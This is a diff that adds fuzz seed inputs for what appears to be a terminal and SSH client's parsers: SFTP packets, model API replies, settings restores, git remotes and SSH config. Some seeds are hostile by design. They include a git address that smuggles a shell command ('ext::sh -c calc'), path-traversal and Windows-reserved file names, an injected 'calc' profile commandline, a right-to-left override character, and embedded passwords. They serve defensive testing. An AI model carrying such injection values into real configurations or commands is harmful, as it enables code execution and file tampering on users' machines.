              "keybindings": [{"keys": "ctrl+shift+t", "command": "newTab"}]} // comment
@@ -791,6 +1218,14 @@ inline const std::vector<Target>& Targets() {
         {"sftp", Sftp,
          {Bytes("\0\0\0\x05\x02\0\0\0\x03") +
               Bytes("\0\0\0\x1b\x68\0\0\0\x01\0\0\0\x01\0\0\0\x05/home\0\0\0\x05/home\0\0\0\0")}},
+        {"sftp-files", SftpFiles,
+         {// a file: its handle, its size, some of it, the end, closed
+          Bytes("\0" "\x66\0\x05\0\0\0\x01h" "\x69\0\x0c\0\0\0\x01\0\0\0\0\0\0\0\x05" "\x67\0\x09\0\0\0\x05hello" "\x65\0\x04\0\0\0\x01"),
+          // a folder with a file and a folder in it (names that Windows can't have), the end of the list, closed
+          Bytes("\x01" "\x66\0\x05\0\0\0\x01h" "\x68\0\x2e\0\0\0\x02" "\0\0\0\x06..\\a:b\0\0\0\0\0\0\0\x04\0\0\x81\xa4" "\0\0\0\x04" "con.\0\0\0\0\0\0\0\x04\0\0\x41\xed"
+                "\x65\0\x04\0\0\0\x01" "\x65\0\x04\0\0\0\0" "\x66\0\x05\0\0\0\x01i" "\x65\0\x04\0\0\0\x01" "\x65\0\x04\0\0\0\0"),
+          Bytes("\x02" "\x66\0\x05\0\0\0\x01h" "\x68\0\x2e\0\0\0\x02" "\0\0\0\x06..\\a:b\0\0\0\0\0\0\0\x04\0\0\x81\xa4" "\0\0\0\x04" "con.\0\0\0\0\0\0\0\x04\0\0\x41\xed"
+                "\x65\0\x04\0\0\0\x01" "\x65\0\x04\0\0\0\0" "\x66\0\x05\0\0\0\x01i" "\x65\0\x04\0\0\0\x01" "\x65\0\x04\0\0\0\0")}},
         {"rfb", Rfb,
          {Bytes("RFB 003.008\n\x01\x01\0\0\0\0\0\x10\0\x08") +
               Bytes("\x20\x18\0\x01\0\xff\0\xff\0\xff\x10\x08\0\0\0\0\0\0\0\x04test") +
@@ -822,7 +1257,10 @@ inline const std::vector<Target>& Targets() {
           "\"finishReason\":\"STOP\"}]}\r\n\r\n",
           "data: {\"choices\":[{\"delta\":{\"content\":\"<think>a</think>b\",\"tool_calls\":[{\"index\":0,\"id\":\"c\","
           "\"function\":{\"name\":\"run\",\"arguments\":\"{\\\"x\\\"\"}}]}}]}\n\n",
-          "{\"data\":[{\"id\":\"m1\"}],\"models\":[{\"name\":\"models/g\",\"displayName\":\"G\"}]}"}},
+          "{\"data\":[{\"id\":\"m1\"}],\"models\":[{\"name\":\"models/g\",\"displayName\":\"G\"}]}",
+          "data: {\"choices\":[{\"delta\":{\"tool_calls\":[{\"index\":0,\"id\":\"c\",\"function\":{\"name\":\"keys\",\"arguments\":"
+          "\"{\\\"keys\\\":[{\\\"text\\\":\\\"ls\\\"},{\\\"key\\\":\\\"Ctrl+C\\\"}]}\"}}]}}]}\n\n",
+          "{\"error\":{\"message\":\"model not found\"},\"url\":\"http://127.0.0.1:443\",\"model\":\"m\"}"}},
         {"markdown", Markdown,
          {"# Title\n\n- a\n  - b\n1. one\n\n```bash\n$ ls -la\nout\n```\n| a | b |\n|---|---|\n| 1 | 2 |\n> quote\n"
           "**bold** *it* `code` [link](http://x) ~~s~~\n---\n"}},
@@ -836,7 +1274,12 @@ inline const std::vector<Target>& Targets() {
           "[s]\nk = \"v\" # c\nn = 1979-05-27T07:32:00Z\n"}},
         {"structured", Structured,
          {"{\"a\": [1, 2, {\"b\": null}], \"c\": \"\\u00e9\"}", "a: 1\nb:\n  - x\n  - y: [1, 2]\nc: |\n  text\n",
-          "name,size\n\"a, b\",1\nc,\"2\"\"\"\n", "NAME   STATUS   AGE\nweb    Running  5d\n"}},
+          "name,size\n\"a, b\",1\nc,\"2\"\"\"\n", "NAME   STATUS   AGE\nweb    Running  5d\n",
+          "{'name': 'web', 'env': {'DEBUG': True, 'PATH': '/usr/bin:/bin:/usr/local/bin'}, 'tags': ['a', \"b's\"]}",
+          "Map(2) { a: [ 1, undefined ], fn: [Function: run] }", "Array ( [name] => web [ports] => Array ( [0] => 80 ) [o] => O'B )",
+          "array(1) {\n  [\"tags\"]=>\n  array(1) {\n    [0]=>\n    string(1) \"a\"\n  }\n}\n",
+          std::string(250, '[') + "None, 'a', 1" + std::string(250, ']'),
+          "x" + std::string(40, '"') + ",y\n\"\n\" \"z\",1\n"}},
         {"password-managers", PasswordManagers,
          {"[{\"id\":\"abc\",\"title\":\"GitHub\",\"additional_information\":\"me\",\"urls\":[{\"href\":\"x\"}]}]",
           "[{\"id\":\"1\",\"type\":1,\"name\":\"n\",\"login\":{\"username\":\"u\",\"password\":\"p\"}}]",
@@ -858,6 +1301,7 @@ inline const std::vector<Target>& Targets() {
                 "\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x40\x00\x00\x00PE\x00\x00\x64\x86\x06\x00\x00\x00\x00\x00"
                 "\x00\x00\x00\x00\x00\x00\x00\x00\xf0\x00\x22\x00"),
           "echo \"Error: claude native binary not installed.\" >&2\nexit 1\n",
+          Bytes("MZ") + std::string(58, '\0') + "\xfa\xff\xff\xff",  // its PE header said to be just under 4 GB in
           "@ECHO off\r\nSET dp0=%~dp0\r\n\"%dp0%\\node_modules\\@anthropic-ai\\claude-code\\bin\\claude.exe\" %*\r\n",
           "\x0c" "C:\\npm\\tools\"%dp0%\\node.exe\" \"%~dp0\\a.exe\" \\\\srv\\share\\b.exe"}},
         {"ssh-files", SshFiles,
@@ -888,9 +1332,31 @@ inline const std::vector<Target>& Targets() {
              "serialPorts": [{"name": "s", "port": "COM3", "baud": 115200, "dataBits": 8, "parity": "none"}],
              "dosbox": {"emulators": [{"id": "e", "name": "E", "path": "C:\\e.exe"}],
                         "games": [{"name": "g", "folder": "C:\\g", "commands": ["run"], "drives": [{"letter": "D", "path": "C:\\d"}]}]}})"}},
+        {"settings-restore", SettingsRestore,
+         {R"({"theme": "dark", "lastUpdateCheck": "2026-01-01T00:00:00Z", "profiles": [{"name": "a", "commandline": "cmd"}]})" "\x01"
+          R"({// theirs
+             "settingsRepository": {"address": "https://example.org/x.git"}, "lastUpdateCheck": "9999", "settingsRepositor\u0079": 1,
+             "profiles": [{"name": "a", "commandline": "calc"}, {"name": "b\u202e", "environment": {"DB_PASS": "x"}}], "zeta": 1})",
+          R"({"activeTab": 0, "tabs": [{"tree": {"type": "split", "first": {"type": "pane", "profile": "p"}, "second": {}}}]})",
+          R"({"workspaces": [{"name": "Dev", "tabs": []}], "a": ["vault:one", "cred:two", "bw:three", "cred:two"]})",
+          R"({"a": "mysql -u me -phunter2", "b": "curl -u me:pw https://example.com", "c": "sshpass -p x ssh h", /* API_KEY=abcdef */ "maxTokens": 5,
+             "d": "-o PasswordAuthentication=no", "token": "vault:x", "e": "password=\"vault:x\" https://me:pw@example.com/"})"}},
+        {"git-settings", GitSettings,
+         {"https://example.com/me/settings.git", "git@example.com:me/settings.git", "ssh://git@[::1]:22/x.git", "C:\\Settings\\repo.git", "ext::sh -c calc",
+          "\\\\server\\share\\repo", "feature/a.b", "termi-nous/pcs\\laptop", "a/.GIT./b/git~1/con", "C:\\Windows;\"C:\\Program Files\\Git\\cmd\";.;C:\\here\\",
+          R"({"address": "https://example.com/x", "branch": "main", "folder": "pc", "files": ["settings.json", "x", 3]})", "say \"hi\" \\\\\" a\\",
+          "\x1b[31mremote: https://me:tok@example.com/x\x1b[0m\r\nfatal: password=abcdefgh\n"}},
+        {"workspaces", Workspaces,
+         {R"({"activeTab": 0, "monitor": "x", "tabs": [{"title": "a", "broadcast": true, "tree": {"type": "split", "axis": "vertical", "ratio": 0.3,
+             "first": {"type": "pane", "profile": "p", "cwd": "C:\\"}, "second": {"type": "split", "axis": "horizontal", "ratio": 7,
+             "first": {"type": "pane", "variant": "v"}, "second": {}}}}, {"tree": {"type": "pane", "profile": "q"}}]})",
+          R"({"tabs": [{"tree": {"type": "split", "first": {"type": "pane"}}}]})",  // a split with half of it missing
+          R"({"workspaces": [{"name": "Dev", "activeTab": 1, "tabs": [{"tree": {}}]}, {"name": "dev"}, {"name": 3}]})"}},
         {"ssh-config", SshConfigFile,
          {"Host web *.example !bad\n  HostName web.example\n  User me\n  Port 2222\n\nHost=db\n\tProxyJump web\n"
-          "Match host x exec \"true\"\nInclude ~/.ssh/config.d/*\nHost \"quoted name\" other\n"}},
+          "Match host x exec \"true\"\nInclude ~/.ssh/config.d/*\nHost \"quoted name\" other\n",
+          "ssh.exe -p 22 -o \"ServerAliveInterval=30\" me@h.example", "bind [127.0.0.1]:8080: x\r\ncannot listen to port: 8080\n",
+          "\x07/a%20b/%zzme@host: ~/src"}},
         {"everything-replies", EverythingReply, {EverythingSeed()}},
         {"rcon", Rcon,
          {tn::rcon::EncodePacket(1, tn::rcon::kAuthResponse, "") +
